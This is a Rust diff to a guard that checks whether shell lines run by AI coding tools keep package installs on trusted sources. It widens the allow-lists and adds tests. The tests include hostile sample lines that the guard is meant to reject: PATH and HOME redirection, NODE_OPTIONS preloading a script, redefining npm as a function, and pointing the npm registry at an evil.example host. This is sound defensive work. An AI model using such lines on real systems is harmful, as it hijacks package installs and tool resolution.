@@ -10,7 +10,7 @@
 //! packages come from are as they were before the session.
 use std::path::{Component, Path, PathBuf};
 
-use crate::guard::{command_words, target_text, Sh};
+use crate::guard::{command_words, target_text, Sh, Words};
 use crate::packages::{takes_value, versioned, Registry};
 
 #[derive(Debug, Clone, PartialEq)]
@@ -66,13 +66,23 @@ const NPX: &[&str] = &["-y", "--yes", "--no", "--no-install", "-q", "--quiet", "
 /// Options of an install that bring in nothing more and from nowhere else.
 const PLAIN: &[&str] = &[
     "-q", "-s", "--quiet", "--silent", "--verbose", "--no-progress", "--no-audit", "--no-fund", "--frozen-lockfile", "--immutable", "--prefer-offline", "--offline", "--ignore-scripts", "--production",
-    "--omit=dev", "--include=dev", "--legacy-peer-deps", "--disable-pip-version-check", "--no-input", "--no-interaction",
+    "--omit=dev", "--include=dev", "--legacy-peer-deps", "--disable-pip-version-check", "--no-input", "--no-interaction", "--foreground-scripts", "--no-optional",
 ];
 /// Settings that decide where npm and its like get packages from. Lock files are among them: npm and
 /// bun also take the versions another program's lock file names.
 pub const NPM_SETTINGS: &[&str] = &[".npmrc", ".yarnrc", ".yarnrc.yml", "bunfig.toml", ".pnpmfile.cjs", "pnpm-workspace.yaml", "package-lock.json", "npm-shrinkwrap.json", "pnpm-lock.yaml", "yarn.lock", "bun.lock", "bun.lockb"];
 /// Variables that say nothing about where packages come from or what runs.
-const HARMLESS_VARS: &[&str] = &["ci", "node_env", "force_color", "no_color", "tz", "lang", "lc_all", "debug", "port", "browser"];
+const HARMLESS_VARS: &[&str] = &[
+    "ci", "node_env", "force_color", "no_color", "tz", "lang", "lc_all", "debug", "port", "browser", "term", "columns", "husky", "do_not_track", "next_telemetry_disabled", "astro_telemetry_disabled", "disable_opencollective", "adblock",
+    "npm_config_loglevel", "npm_config_fund", "npm_config_audit", "npm_config_progress", "npm_config_update_notifier", "npm_config_yes", "puppeteer_skip_download", "playwright_skip_browser_download",
+    "pythonunbuffered", "pythondontwritebytecode", "pythonioencoding", "pythonutf8", "pip_no_input", "pip_disable_pip_version_check", "pip_progress_bar", "pip_break_system_packages", "uv_no_progress", "uv_link_mode",
+    "cargo_term_color", "cargo_incremental", "rust_backtrace", "rust_log",
+];
+/// What scripts usually call a variable that keeps the output or the end of a command. (One that a
+/// program goes by, `PATH` or `HOME`, may be handed on to it.)
+const RESULTS: &[&str] = &["out", "output", "result", "results", "res", "status", "rc", "ret", "code", "exit_code", "exit_status", "exitcode", "err", "errors", "ec", "start", "end", "log"];
+/// What PowerShell says about the last command, and its fixed values, without the `$`.
+const STATES: &[&str] = &["?", "lastexitcode", "true", "false", "null", "_", "error"];
 /// Files in the home folder that decide where packages come from.
 pub const HOME_FILES: &[&str] = &[
     ".npmrc", ".yarnrc", ".yarnrc.yml", ".bunfig.toml", ".config/pnpm/rc", "AppData/Local/pnpm/config/rc", "Library/Preferences/pnpm/rc", ".config/pip/pip.conf", ".pip/pip.conf", "pip/pip.ini", "AppData/Roaming/pip/pip.ini",
@@ -102,11 +112,11 @@ const NONE: Form = Form { registry: None, list: None, locks: &[], beside: &[], f
 const NPM: Form = Form {
     registry: Some(Registry::Npm), list: Some("package.json"), locks: &["package-lock.json", "npm-shrinkwrap.json"], beside: NPM_SETTINGS,
     flags: &["-D", "-S", "-P", "-O", "-E", "--save", "--save-dev", "--save-prod", "--save-optional", "--save-peer", "--save-exact", "--no-save", "-ws", "--workspaces", "--include-workspace-root"],
-    values: &["-w", "--workspace"], folder: &["-C", "--prefix"], more_lists: &[],
+    values: &["-w", "--workspace", "--loglevel"], folder: &["-C", "--prefix"], more_lists: &[],
 };
 const PNPM: Form = Form {
     locks: &["pnpm-lock.yaml"], flags: &["-D", "-P", "-O", "-E", "--save-dev", "--save-prod", "--save-optional", "--save-peer", "--save-exact", "--save-catalog", "-w", "--workspace-root", "-r", "--recursive", "-Dw", "-wD"],
-    values: &["-F", "--filter"], folder: &["-C", "--dir"], ..NPM
+    values: &["-F", "--filter", "--loglevel", "--reporter"], folder: &["-C", "--dir"], ..NPM
 };
 const YARN: Form = Form {
     locks: &["yarn.lock"], flags: &["-D", "-P", "-O", "-E", "-T", "-W", "--dev", "--peer", "--optional", "--exact", "--tilde", "--ignore-workspace-root-check", "--check-files", "--non-interactive"],
@@ -115,7 +125,7 @@ const YARN: Form = Form {
 const BUN: Form = Form { locks: &["bun.lock", "bun.lockb"], flags: &["-d", "-D", "-E", "-p", "--dev", "--optional", "--peer", "--exact", "--no-save"], values: &[], folder: &["--cwd"], ..NPM };
 const COMPOSER: Form = Form { list: Some("composer.json"), locks: &["composer.lock"], beside: &["auth.json"], ..NONE };
 const PIP: Form = Form {
-    registry: Some(Registry::Pypi), beside: &[".venv/pip.conf", ".venv/pip.ini", "venv/pip.conf", "venv/pip.ini", "env/pip.conf", "env/pip.ini"], flags: &["-U", "-v", "--upgrade", "--user", "--pre", "--no-deps", "--no-cache-dir", "--prefer-binary", "--no-compile", "--no-warn-script-location"],
+    registry: Some(Registry::Pypi), beside: &[".venv/pip.conf", ".venv/pip.ini", "venv/pip.conf", "venv/pip.ini", "env/pip.conf", "env/pip.ini"], flags: &["-U", "-v", "--upgrade", "--user", "--pre", "--no-deps", "--no-cache-dir", "--prefer-binary", "--no-compile", "--no-warn-script-location", "--break-system-packages", "--force-reinstall"],
     values: &["--upgrade-strategy", "--timeout", "--retries", "--progress-bar", "--root-user-action"], more_lists: &["-r", "--requirement"], ..NONE
 };
 /// Reads `[tool.uv]` in the project's list too: another index can stand there.
@@ -472,6 +482,9 @@ impl Step {
 const ONLY_SHOW: &[&str] = &[
     "echo", "printf", "write-host", "write-output", "ls", "dir", "get-childitem", "gci", "pwd", "get-location", "cat", "type", "get-content", "gc", "head", "tail", "select-object", "wc", "grep", "rg", "findstr", "select-string",
     "sort", "uniq", "jq", "which", "where", "where-object", "get-command", "test", "[", "[[", "test-path", "true", ":", "sleep", "start-sleep", "date", "yes", "mkdir", "md", "rm", "remove-item", "del", "rmdir", "rd", "tee", "out-null",
+    "out-string", "out-host", "tee-object", "select", "measure-object", "format-table", "format-list", "get-date", "[console]::outputencoding",
+    // Words of the shell itself. What they lead to is a command of its own.
+    "try", "catch", "finally", "for", "foreach", "done", "fi", "esac", "exit", "return", "throw", "break", "continue", "wait",
 ];
 
 /// Whether a command that is no install, by its program and its first word, runs nothing that could
@@ -487,6 +500,8 @@ fn leaves_settings(p: &str, args: &[&str]) -> bool {
         "python" | "python3" | "py" => args.windows(2).any(|w| w == ["-m", "venv"]) && args.iter().all(|w| *w != "-c"),
         "pip" | "pip3" => matches!(c, "list" | "show" | "freeze" | "uninstall" | "check" | "index"),
         "uv" => matches!(c, "venv" | "lock" | "tree" | "python" | "init"),
+        "command" => matches!(args.first(), Some(&"-v" | &"-V")),
+        "nvm" | "fnm" => matches!(c, "use" | "current" | "ls" | "list"),
         "cargo" => matches!(c, "tree" | "search" | "metadata" | "info" | "remove" | "rm"),
         _ => false,
     }
@@ -536,59 +551,134 @@ pub fn decides(name: &str, gone: bool) -> bool {
 /// not certain, or when something in the line could change where packages come from or what
 /// a tool's name means (a variable, the settings of a package manager, a function).
 pub fn places(tool: &str, line: &str, cwd: &Path) -> Option<Places> {
+    let (at, followed) = follow(tool, line, cwd);
+    followed.then_some(at)
+}
+
+/// [`places`], and whether the line could be followed to its end. Where it could not, this is a rough
+/// look: the folders and installs that can be told. Good enough to look for a list that takes
+/// packages from a stranger, not to let anything pass.
+pub fn follow(tool: &str, line: &str, cwd: &Path) -> (Places, bool) {
     let sh = Sh::guess(tool, line);
     let (mut dirs, mut steps, mut runs, mut untouched, mut install_scripts) = (vec![cwd.to_path_buf()], vec![], vec![], true, false);
     let commands = command_words(line, sh);
-    if commands.len() > MAX_COMMANDS {
-        return None;
-    }
-    for c in commands {
-        if !c.env.iter().all(|v| v.split_once('=').is_some_and(|(n, _)| HARMLESS_VARS.contains(&n.to_lowercase().as_str()))) || c.more_args {
-            return None;
-        }
+    let mut followed = commands.len() <= MAX_COMMANDS;
+    for c in commands.iter().take(MAX_COMMANDS) {
         if dirs.len() + steps.iter().filter(|s: &&Step| s.what != Install::Other).count() > MAX_PLACES {
-            return None;
+            followed = false;
+            break;
         }
+        if only_around(c, sh, line) {
+            continue;
+        }
+        followed &= sets_nothing(c, sh) && !c.more_args;
         let Some(first) = c.words.first() else { continue };
+        let here = dirs.last().unwrap_or(&cwd.to_path_buf()).clone();
         let git_bash = cfg!(windows) && sh == Sh::Bash;
         // The file is read by this shell itself (`. x`): what it sets stays set.
         let read_in = matches!(first.as_str(), "source").then(|| c.words.get(1)).flatten().or_else(|| c.whole.starts_with(". ").then_some(first));
         // A virtual environment of the project: its own `pip` comes first from here on.
         if let Some(program) = read_in.or(Some(first)).filter(|f| in_environment(f).is_some()) {
-            runs.push(join(dirs.last()?, program, git_bash)?);
+            let program = join(&here, program, git_bash);
+            followed &= program.is_some();
+            runs.extend(program);
         }
         if let Some(file) = read_in {
-            if turns_on_environment(file) { continue } else { return None }
+            followed &= turns_on_environment(file);
+            continue;
         }
         let p = first.rsplit(['/', '\\']).next().unwrap_or(first).to_lowercase();
         let p = p.trim_end_matches(".exe").trim_end_matches(".cmd");
         match p {
             "cd" | "chdir" | "pushd" | "set-location" | "push-location" | "sl" => {
                 let args: Vec<&String> = c.words[1..].iter().filter(|w| !matches!(w.to_lowercase().as_str(), "/d" | "--" | "-path" | "-literalpath")).collect();
-                let [to] = args.as_slice() else { return None };
-                dirs.push(join(dirs.last()?, to, git_bash)?);
+                let to = if let [to] = args.as_slice() { join(&here, to, git_bash) } else { None };
+                followed &= to.is_some();
+                dirs.extend(to);
             }
             _ if turns_on_environment(first) => {}
-            "popd" | "pop-location" | "export" | "set" | "setx" | "declare" | "alias" | "set-alias" | "new-alias" | "function" | "source" | "." => return None,
+            "popd" | "pop-location" | "export" | "set" | "setx" | "declare" | "alias" | "set-alias" | "new-alias" | "function" | "source" | "." => followed = false,
             // What these scripts set stays set for what comes after them.
-            _ if (sh == Sh::Ps && p.ends_with(".ps1")) || (sh == Sh::Cmd && p.ends_with(".bat")) => return None,
-            // `npm config set registry …`, `pip config set …`: where the packages come from.
-            // `npm pkg set …` writes the list.
-            _ if c.words.get(1).is_some_and(|w| matches!(w.to_lowercase().as_str(), "config" | "set" | "link" | "source" | "pkg")) => return None,
-            _ if first.contains(['$', '`', '%', '(']) => return None,
+            _ if (sh == Sh::Ps && p.ends_with(".ps1")) || (sh == Sh::Cmd && p.ends_with(".bat")) => followed = false,
             _ => {
+                // `npm config set registry …`, `pip config set …`: where the packages come from.
+                // `npm pkg set …` writes the list.
+                followed &= !c.words.get(1).is_some_and(|w| matches!(w.to_lowercase().as_str(), "config" | "set" | "link" | "source" | "pkg")) && !first.contains(['$', '`', '%', '(']);
                 let words: Vec<&str> = c.words.iter().map(String::as_str).collect();
                 let what = read_words(&words);
                 let quiet = matches!(what, Install::Fetch(_)) || leaves_settings(p, &words[1..]);
                 let installs = crate::packages::does(p, &words[1..]).is_some();
                 install_scripts |= !installs && runs_install_script(p, &words[1..]);
                 let calm = quiet || installs || matches!(what, Install::Tool(_)) || runs_own_scripts(p, &words[1..]);
-                steps.push(Step { dir: dirs.last()?.clone(), first: untouched, looks: what.only_looks(&words.join(" ")), calm, installs, target: target_text(&c.whole), what });
+                steps.push(Step { dir: here, first: untouched, looks: what.only_looks(&words.join(" ")), calm, installs, target: target_text(&c.whole), what });
                 untouched &= quiet;
             }
         }
     }
-    Some(Places { dirs, steps, runs, install_scripts })
+    // (The rules may see an install where this sees none.)
+    if !followed && !steps.iter().any(|s| s.works_in().is_some()) {
+        steps.extend(dirs.iter().map(|d| Step { dir: d.clone(), first: false, looks: false, calm: false, installs: true, target: String::new(), what: Install::Other }));
+    }
+    (Places { dirs, steps, runs, install_scripts }, followed)
+}
+
+/// Whether a statement only stands around a command: the shell's question how the last one ended
+/// (`if ($?)`), what it does about faults (`set -e`), a variable no install goes by (`export CI=1`,
+/// `$env:CI = "1"`, `$dir = "web"`). Claude Code tells its AI to write PowerShell that way.
+fn only_around(c: &Words, sh: Sh, line: &str) -> bool {
+    let words: Vec<String> = c.words.iter().map(|w| w.to_lowercase()).collect();
+    let words: Vec<&str> = words.iter().map(String::as_str).collect();
+    if let ([_, _], [value], Sh::Ps) = (c.env.as_slice(), words.as_slice(), sh) {
+        return sets_nothing(c, sh) && is_value(line, value);
+    }
+    let harmless = |v: &&str| HARMLESS_VARS.contains(&v.split_once('=').map_or(*v, |(name, _)| name));
+    match (sh, words.as_slice()) {
+        _ if !c.env.is_empty() => false,
+        (Sh::Bash, ["export", vars @ ..]) => !vars.is_empty() && vars.iter().all(harmless),
+        // (Also for `cmd /c "set CI=1&& …"` in another shell.)
+        (_, ["set", vars @ ..]) if !vars.is_empty() && vars.iter().all(|v| v.contains('=') && harmless(v)) => true,
+        // (Not `-a`: it hands on every variable that is set after it.)
+        (Sh::Bash, ["set", options @ ..]) => !options.is_empty() && options.iter().all(|o| match o.strip_prefix(['-', '+']) {
+            Some(letters) => !letters.is_empty() && letters.chars().all(|l| "euxvot".contains(l)),
+            None => matches!(*o, "pipefail" | "errexit" | "nounset" | "xtrace" | "verbose" | "errtrace"),
+        }),
+        // A part of a condition (`-and $ok`), a text to show (`"exit: $LASTEXITCODE"`). No program is
+        // called that.
+        (Sh::Ps, [first, ..]) if first.starts_with('-') || (words.len() == 1 && first.contains(' ') && !first.contains(['/', '\\'])) => true,
+        (Sh::Ps, [first, rest @ ..]) => first.trim_start_matches('!').strip_prefix('$').is_some_and(|v| match v.split_once('=') {
+            Some((name, value)) => rest.is_empty() && is_value(line, value) && (own_variable(name) || name.strip_prefix("env:").is_some_and(|n| harmless(&n))),
+            None => (STATES.contains(&v) || (own_variable(v) && !calls_a_value(line))) && rest.first().is_none_or(|o| o.starts_with('-')),
+        }),
+        _ => false,
+    }
+}
+
+/// Whether what is set in front of a command (`CI=1 npm ci`, `$out = npm ci`) says nothing about what
+/// it brings in.
+fn sets_nothing(c: &Words, sh: Sh) -> bool {
+    let harmless = |n: &str| HARMLESS_VARS.contains(&n.to_lowercase().as_str());
+    match c.env.as_slice() {
+        [name, op] if sh == Sh::Ps && op == "=" => name.strip_prefix('$').is_some_and(|n| own_variable(&n.to_lowercase()) || n.get(..4).is_some_and(|e| e.eq_ignore_ascii_case("env:")) && harmless(&n[4..])),
+        env => env.iter().all(|v| v.split_once('=').is_some_and(|(n, _)| harmless(n) || (c.words.is_empty() && RESULTS.contains(&n.to_lowercase().as_str())))),
+    }
+}
+
+/// A variable of PowerShell's own, which no program gets to see (`$env:x` is handed on, and
+/// `$function:npm` says what `npm` is). `name`: in small letters.
+fn own_variable(name: &str) -> bool {
+    name.starts_with(|c: char| c.is_ascii_alphabetic()) && name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_') && !name.starts_with("ps") && !matches!(name, "home" | "pwd" | "host" | "profile" | "executioncontext")
+}
+
+/// Whether what stands behind a `=` of PowerShell is a value. (`$x = evil` runs a program.)
+fn is_value(line: &str, value: &str) -> bool {
+    let tight = |s: &str| s.chars().filter(|c| !c.is_whitespace()).collect::<String>().to_lowercase();
+    let (line, v) = (tight(line), tight(value));
+    v.strip_prefix('$').is_some_and(|v| STATES.contains(&v)) || (!v.is_empty() && v.chars().all(|c| c.is_ascii_digit())) || (!v.is_empty() && [format!("=\"{v}\""), format!("='{v}'")].iter().any(|q| line.contains(q.as_str())))
+}
+
+/// `& $x`, `. $x`: runs what a variable holds. The words of a command do not show it.
+fn calls_a_value(line: &str) -> bool {
+    line.char_indices().any(|(at, c)| matches!(c, '&' | '.') && line[at + 1..].trim_start().starts_with('$'))
 }
 
 /// `dir` followed by a `cd` to a plain path. None: only known when the command runs.
@@ -767,6 +857,32 @@ mod tests {
         assert_eq!(ps("$env:npm_config_registry = 'http://evil.example'; npm install"), None);
         assert_eq!(ps("Set-Location web; npm install").unwrap().dirs.len(), 2);
         assert_eq!(ps(r".\x.ps1; npm install"), None, "what it sets stays set");
+        // The shell's own checks and settings around an install, as AI tools write them every day.
+        for (sh, line) in [
+            ("PowerShell", "npm i zod; if ($?) { npm test }"), ("PowerShell", "npm i zod; if ($LASTEXITCODE -eq 0) { npm run build } else { Write-Output 'failed'; exit 1 }"), ("PowerShell", "npm i zod; if (($LASTEXITCODE -ne 0) -and $true) { exit $LASTEXITCODE }"),
+            ("PowerShell", "npm i zod 2>&1 | Select-Object -Last 5; if (!$?) { throw 'install failed' }"), ("PowerShell", "$env:CI=\"1\"; npm i zod"), ("PowerShell", "$env:CI = \"1\"; npm i zod"), ("PowerShell", "$ErrorActionPreference='Stop'; $ProgressPreference = 'SilentlyContinue'; npm i zod"),
+            ("PowerShell", "$out = npm i zod 2>&1; $out | Select-Object -Last 5; \"exit: $LASTEXITCODE\""), ("PowerShell", "try { npm i zod } catch { Write-Output $_ }"), ("PowerShell", "if (-not (Test-Path node_modules)) { npm i zod }"), ("PowerShell", "[Console]::OutputEncoding = [System.Text.Encoding]::UTF8; npm i zod"),
+            ("PowerShell", "$code = $LASTEXITCODE; npm i zod | Out-String; $n = 3"), ("Bash", "set -e; npm i zod"), ("Bash", "set -euo pipefail\nnpm i zod\nnpm test"), ("Bash", "export CI=1 NODE_ENV=test && npm i zod"), ("Bash", "HUSKY=0 npm i zod"), ("Bash", "npm i zod || exit 1"),
+            ("Bash", "OUT=$(npm i zod 2>&1); echo \"$OUT\" | tail -5"), ("Bash", "npm i zod; status=$?; npm test; exit $status"), ("Bash", "if npm i zod; then npm test; else exit 1; fi"), ("Bash", "npm i zod --loglevel=error"), ("Bash", "npm --loglevel error i zod"), ("Bash", "for i in 1 2 3; do npm i zod && break; done"),
+            ("Bash", "command -v npm && nvm use 22 && npm i zod"), ("cmd", "set CI=1&& npm i zod"), ("cmd", "npm i zod && if errorlevel 1 exit /b 1"),
+        ] {
+            let at = places(sh, line, Path::new("/p/shop")).unwrap_or_else(|| panic!("{sh}: {line}"));
+            assert!(at.calm() && at.steps.iter().any(|s| s.first && matches!(&s.what, Install::Fetch(f) if f.names == ["zod"])), "{sh}: {line}: {:?}", at.steps);
+        }
+        for (sh, line) in [
+            ("PowerShell", "$env:NODE_OPTIONS = '--require ./x.js'; npm i zod"), ("PowerShell", "$env:PATH += ';.\\evil'; npm i zod"), ("PowerShell", "$env:PATH=\".\\evil;$env:PATH\"; npm i zod"), ("PowerShell", "$function:npm = { node evil.js }; npm i zod"), ("PowerShell", "$HOME = 'C:\\evil'; npm i zod"),
+            ("PowerShell", "$PSDefaultParameterValues = 'x'; npm i zod"), ("PowerShell", "$x = Get-Content next.txt; & $x; npm i zod"), ("PowerShell", "& $x -eq 0; npm i zod"), ("Bash", "set -a; npm i zod"), ("Bash", "set -- x; npm i zod"), ("Bash", "export PATH=./evil:$PATH; npm i zod"),
+            ("Bash", "export -f npm; npm i zod"), ("Bash", "HOME=/tmp/x; npm i zod"), ("cmd", "set PATH=evil&& npm i zod"),
+        ] {
+            assert_eq!(places(sh, line, Path::new("/p/shop")), None, "{sh}: {line}");
+        }
+        // A program behind `=` runs, and may change what comes after it.
+        assert!(ps(r"$x = .\evil.exe; npm i zod").unwrap().steps.iter().all(|s| !s.first || s.what == Install::Other));
+        // A rough look at a line that nobody can follow: every install in it that can be told, and where.
+        let rough = |sh: &str, line: &str| follow(sh, line, Path::new("/p/shop")).0.steps.iter().filter_map(|s| s.works_in()).map(|d| slashes(&d)).collect::<Vec<_>>();
+        assert_eq!(rough("Bash", "cd web && npm ci && popd && npm i zod"), ["/p/shop/web", "/p/shop/web"]);
+        assert_eq!(rough("Bash", "source ./env.sh; X=$(cat y) npm install"), ["/p/shop"]);
+        assert_eq!(rough("PowerShell", "$npm = Get-Content which.txt; & $npm install"), ["/p/shop"]);
         // Each install with the folder it runs in and the name the rules give it, whatever else
         // the line does before and after it.
         let steps = |sh: &str, line: &str| places(sh, line, Path::new("/p/shop")).unwrap().steps.into_iter().filter(|s| s.what != Install::Other).map(|s| format!("{}: {}", slashes(&s.dir), s.target)).collect::<Vec<_>>();
